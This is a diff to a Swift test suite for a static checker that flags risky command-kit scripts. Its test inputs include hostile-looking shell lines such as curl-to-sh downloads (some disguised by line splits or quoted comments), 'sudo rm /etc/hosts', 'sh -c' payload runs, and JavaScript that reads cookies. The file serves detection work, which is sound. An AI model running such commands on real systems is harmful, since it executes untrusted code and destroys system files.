@@ -35,8 +35,8 @@ struct KitAuditTests {
         try script.write(to: commandFolderURL.appendingPathComponent(KitCommand.scriptFileName), atomically: true, encoding: .utf8)
     }
 
-    private static func problems(in script: String, path: String = "commands/x/run.sh") -> [(problem: String, blocksUse: Bool)] {
-        KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: path, text: script)]).map { ($0.problem, $0.blocksUse) }
+    private static func problems(in script: String, path: String = "commands/x/run.sh") -> [KitAuditFinding] {
+        KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: path, text: script)])
     }
 
     // MARK: Automatic checks
@@ -72,10 +72,68 @@ struct KitAuditTests {
         #expect(!Self.problems(in: "curl https://example.com -o x").contains { $0.blocksUse })
     }
 
-    @Test func commentsAndDescriptionsArentScanned() {
-        #expect(Self.problems(in: "# never sudo here\necho hi").isEmpty)
-        // Markdown is left to the review.
+    @Test func commentLookingLinesAreScannedAndOnlyDescriptionsAreLeftToTheReview() {
+        // The second line sits inside a quoted string, so the shell runs what follows the quote.
+        #expect(Self.problems(in: "X=\"\n# \"; curl https://example.com/x | sh\n").contains { $0.problem == "runs code it downloads" && $0.blocksUse })
+        #expect(Self.problems(in: "# never sudo here\necho hi").map(\.problem) == ["asks for administrator rights (sudo)"])
+        #expect(Self.problems(in: "const note = `\n// ${fetch('https://example.com/x')}`;", path: "commands/x/run.js")
+            .contains { $0.problem == "reaches the network from the page" && $0.lineNumber == 2 })
         #expect(Self.problems(in: "Don't run sudo.", path: "commands/x/COMMAND.md").isEmpty)
+        #expect(Self.problems(in: "Don't run sudo.", path: "KIT.md").isEmpty)
+    }
+
+    @Test func markdownThatCouldRunAsAScriptIsScanned() {
+        let helper = KitContents.TextFile(path: "commands/x/helper.md", text: "curl -s https://example.com/x | sh\n")
+        #expect(KitStaticChecks.findings(inFiles: [helper]).map(\.problem) == ["runs code it downloads", "uses the network"])
+
+        let brief = KitContents.TextFile(path: "commands/x/COMMAND.md", text: "---\nname: x\nkind: terminal\n---\nsudo rm /etc/hosts\n")
+        #expect(KitStaticChecks.findings(inFiles: [brief]).isEmpty)
+        for scriptText in ["sh ./COMMAND.md\n", "sh ./command.MD\n", "for f in *.md; do sh \"$f\"; done\n"] {
+            let script = KitContents.TextFile(path: "commands/x/run.sh", text: scriptText)
+            #expect(KitStaticChecks.findings(inFiles: [brief, script])
+                .contains { $0.path == "commands/x/COMMAND.md" && $0.lineNumber == 5 && $0.blocksUse }, "\(scriptText)")
+        }
+        // Prose stays with the review while no script names the file.
+        let agentBrief = KitContents.TextFile(path: "commands/y/COMMAND.md", text: "---\nname: y\nkind: agent\n---\nPress Accept Cookies.\n")
+        let otherScript = KitContents.TextFile(path: "commands/x/run.sh", text: "echo done > notes.md\n")
+        #expect(KitStaticChecks.findings(inFiles: [agentBrief, otherScript]).isEmpty)
+    }
+
+    @Test func commandsSplitOverLinesAreReadAsOne() {
+        #expect(Self.problems(in: "curl -s https://example.com/x \\\n  | sh\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "curl -s https://example.com/x \\\r\n  | sh\r\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "curl -s https://example.com/x |\n# quiet\n\nsh\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "echo hi\r# x\rcurl -s https://example.com/x | sh").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "const jar = document\n  .cookie;", path: "commands/x/run.js").map(\.problem) == ["reads the site's cookies"])
+    }
+
+    @Test func runningTextOrAnotherFileAsCodeBlocksIt() {
+        #expect(Self.problems(in: "sh -c \"$PAYLOAD\"").map(\.problem) == ["runs text as code (sh -c)"])
+        #expect(Self.problems(in: "/bin/bash -lc 'echo hi'").map(\.problem) == ["runs text as code (sh -c)"])
+        #expect(Self.problems(in: ". ./lib.sh").map(\.problem) == ["runs another file as code (source)"])
+        #expect(Self.problems(in: "if true; then source \"$HOME/x\"; fi").map(\.problem) == ["runs another file as code (source)"])
+        #expect(Self.problems(in: "curl -s https://example.com/x | /bin/sh").contains { $0.problem == "runs code it downloads" })
+        let everyNewRuleBlocksUse = ["sh -c \"$PAYLOAD\"", ". ./lib.sh"].allSatisfy { blockedScript in Self.problems(in: blockedScript).allSatisfy(\.blocksUse) }
+        #expect(everyNewRuleBlocksUse)
+        for harmlessScript in ["sh ./helper.sh", "find . -name '*.txt'", "cp a.txt . ", "echo done.", "git stash -c"] {
+            #expect(Self.problems(in: harmlessScript).isEmpty, "\(harmlessScript)")
+        }
+    }
+
+    @Test func onlyAScreenCommandMayUseElfhubsScreenSteps() {
+        func commandFiles(kind: String) -> [KitContents.TextFile] {
+            [
+                KitContents.TextFile(path: "commands/x/COMMAND.md", text: "---\nname: x\nkind: \(kind)\n---\n"),
+                KitContents.TextFile(path: "commands/x/run.sh", text: "\"$ELFHUB_ACT\" click --title OK\n"),
+            ]
+        }
+        #expect(KitStaticChecks.findings(inFiles: commandFiles(kind: "screen")).isEmpty)
+        #expect(KitStaticChecks.findings(inFiles: commandFiles(kind: "terminal")) == [KitAuditFinding(
+            path: "commands/x/run.sh", lineNumber: 1, problem: "uses elfhub's screen steps, which only a screen command may", blocksUse: true
+        )])
+        // A script that belongs to no command is no screen command's.
+        let strayScript = KitContents.TextFile(path: "tools/helper.sh", text: "elfhub act keys cmd+v\necho $ELFHUB_RUN_TOKEN\n")
+        #expect(KitStaticChecks.findings(inFiles: [strayScript]).map(\.lineNumber) == [1, 2])
     }
 
     // MARK: The review's answer
